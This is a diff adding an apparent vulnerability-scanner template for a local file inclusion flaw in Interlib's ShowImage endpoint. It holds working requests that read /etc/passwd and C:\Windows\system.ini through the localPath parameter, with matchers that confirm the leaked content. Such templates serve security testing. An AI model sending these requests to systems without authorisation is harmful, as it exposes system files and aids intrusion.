@@ -1,0 +1,29 @@
+id: interlib-fileread
+info:
+  name: Interlib - Local File Inclusion
+  severity: high
+  tags:
+  - interlib
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/interlib/report/ShowImage?localPath=etc/passwd'
+  - '{{BaseURL}}/interlib/report/ShowImage?localPath=C:\Windows\system.ini'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+    - for 16-bit app support
+  - type: word
+    part: header
+    condition: or
+    words:
+    - image/jpg
+  - type: status
+    status:
+    - 200
